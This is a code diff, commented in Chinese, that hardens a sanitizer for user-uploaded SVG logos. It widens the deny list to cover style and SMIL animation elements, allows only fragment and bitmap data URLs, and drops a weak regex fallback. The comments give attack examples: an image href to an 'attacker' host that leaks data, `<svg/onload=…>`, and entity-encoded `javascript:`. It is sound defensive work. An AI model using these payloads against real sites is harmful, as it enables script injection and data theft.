@@ -22,20 +22,47 @@ export function toInlineSvg(svg: string): string {
 /**
  * 可执行 / 会加载外部内容的元素：整棵子树丢掉。
  *
- * `<script>` 与 `<foreignObject>` 之外，`<iframe>`/`<object>`/`<embed>` 在 HTML 解析后
- * 也可能真的去加载东西，一并清掉。
+ * - `script`/`foreignObject`/`iframe`/`object`/`embed`：直接的执行面
+ * - `style`：内联 CSS 可以用 `@import` 与 `url()` 把请求打到外网（数据外带），
+ *   而 Logo 只需要几何与填充色，用不到样式表
+ * - SMIL（`animate`/`set`/`animateColor`/`animateMotion`）：它们能改写父元素的
+ *   `href`，等于把「一个安全的 href」在运行时换成 `javascript:`，事后校验无效
  */
-const DROPPED_TAGS = new Set(['script', 'foreignobject', 'iframe', 'object', 'embed']);
+const DROPPED_TAGS = new Set([
+  'script',
+  'foreignobject',
+  'iframe',
+  'object',
+  'embed',
+  'style',
+  'animate',
+  'set',
+  'animatecolor',
+  'animatemotion',
+  'handler',
+  'listener',
+]);
 
 /** 指向外部或可执行协议的属性名（小写） */
-const URL_ATTRS = new Set(['href', 'xlink:href', 'src', 'action', 'formaction', 'poster', 'data']);
+const URL_ATTRS = new Set([
+  'href',
+  'xlink:href',
+  'src',
+  'action',
+  'formaction',
+  'poster',
+  'data',
+  'target',
+  'ping',
+]);
 
 /**
- * 只接受「不会执行代码」的 URL。
+ * 只接受「不会发起外部请求、不会执行代码」的 URL。
  *
- * 允许 `#fragment`（同文档引用，渐变/遮罩全靠它）、普通相对与 https 链接，
- * 以及明确的位图 data URL；`javascript:`、`vbscript:`、`data:text/html`、
- * 嵌套 `data:image/svg+xml` 一律拒绝。
+ * 白名单只有两项：`#fragment`（同文档引用，渐变/遮罩/`<use>` 全靠它）与位图
+ * `data:` URL。以前这里还放行任意 `http(s)`：内联 SVG 里一个
+ * `<image href="https://attacker/leak?d=…">` 就能在渲染导出预览时把信息外带，
+ * 而 `img-src` 的 CSP 里正好写着 `https:`。自定义 Logo 不需要联网取图。
  */
 function isSafeUrl(value: string): boolean {
   const raw = value.trim();
@@ -47,13 +74,7 @@ function isSafeUrl(value: string): boolean {
     .filter((char) => char > ' ')
     .join('')
     .toLowerCase();
-  if (normalized.startsWith('javascript:') || normalized.startsWith('vbscript:')) {
-    return false;
-  }
-  if (normalized.startsWith('data:')) {
-    return /^data:image\/(png|jpeg|jpg|webp|gif);base64,/.test(normalized);
-  }
-  return true;
+  return /^data:image\/(png|jpeg|jpg|webp|gif);base64,[a-z0-9+/=]+$/.test(normalized);
 }
 
 /** 递归清掉危险元素、事件属性、可执行 URL 与内联样式里的表达式 */
@@ -81,7 +102,8 @@ function scrub(node: Element) {
       if (
         value.includes('javascript:') ||
         value.includes('expression(') ||
-        value.includes('url(')
+        value.includes('url(') ||
+        value.includes('@import')
       ) {
         node.removeAttribute(attr.name);
       }
@@ -110,34 +132,12 @@ function scrubWithDom(svg: string): string | null {
 }
 
 /**
- * 正则兜底：DOM 解析不可用或用户导出的 SVG 本身不是合法 XML 时走这里。
+ * 清理用户导入的 SVG，返回可安全内联的源码；判不清就返回 null。
  *
- * 单独用正则挡不住 `<svg/onload=…>` 这类写法（`/` 紧贴 `on` 时 `\s` 不匹配），
- * 所以它只作为最后一道防线，不再当成主路径。
- */
-function scrubWithRegex(svg: string): string | null {
-  const cleaned = svg
-    .replace(/<script[\s\S]*?<\/script>/gi, '')
-    .replace(/<foreignObject[\s\S]*?<\/foreignObject>/gi, '')
-    // 事件属性：双引号、单引号、无引号三种写法都要覆盖
-    .replace(/\son[a-z]+\s*=\s*("[^"]*"|'[^']*'|[^\s>]+)/gi, '')
-    // 可执行 URL（href / xlink:href / src），保留普通外链与 #fragment 引用
-    .replace(
-      /(href|xlink:href|src)\s*=\s*("\s*(?:javascript|data:text\/html)[^"]*"|'\s*(?:javascript|data:text\/html)[^']*')/gi,
-      '',
-    )
-    .replace(/javascript:/gi, '');
-
-  return /<svg[\s>]/i.test(cleaned) ? cleaned : null;
-}
-
-/**
- * 清理用户导入的 SVG，返回可安全内联的源码；不像 SVG 就返回 null（调用方回落 `<img>`）。
- *
- * 主路径走 DOM：把 SVG 当 XML 解析，逐节点删掉 `<script>`/`<foreignObject>`/`<iframe>`
- * 之类的元素、`on*` 事件属性、`javascript:` / `data:text/html` 这类 URL，
- * 再序列化回来。合成事件属性（也就是把「属性名叫 onload 的值」拼进去）在 DOM 上
- * 不再是属性而是普通文本，正则漏掉的 `<svg/onload=…>` 也就无从生效。
+ * 只走 DOM 白名单这一条路：把 SVG 当 XML 解析，逐节点删掉危险元素与属性，再序列化。
+ * 关键点是**失败即拒收**——以前解析失败会落到一条正则兜底上，而正则天生挡不住
+ * 各种等价写法（`<svg/onload=…>`、未闭合的 `<script>`、`&#106;avascript:`）。
+ * 返回 null 时调用方按 `<img>` 渲染同样的文件，肉眼没差别，但代码不在文档里执行。
  */
 export function sanitizeCustomSvg(svg: string): string | null {
   const inline = toInlineSvg(svg);
@@ -145,10 +145,5 @@ export function sanitizeCustomSvg(svg: string): string | null {
     return null;
   }
 
-  const scrubbed = scrubWithDom(inline);
-  if (scrubbed !== null) {
-    return scrubbed;
-  }
-
-  return scrubWithRegex(inline);
+  return scrubWithDom(inline);
 }
